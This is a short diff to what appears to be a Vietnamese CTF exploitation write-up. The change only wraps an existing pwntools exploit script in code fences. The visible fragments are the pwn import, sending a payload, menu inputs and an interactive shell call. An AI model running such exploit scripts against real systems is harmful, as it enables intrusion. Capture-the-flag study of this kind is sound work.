@@ -134,6 +134,7 @@ p.interactive()
 
 
 ### 2. Kịch bản khai thác :
+```
 #!/usr/bin/env python3
 from pwn import *
 
@@ -209,6 +210,6 @@ p.sendafter(b'input\n',payload)
 p.sendlineafter(b'> ',b'5')
 p.sendlineafter(b'run?\n',b'1')
 p.sendline(b'1')
-
+```
 p.interactive()
 
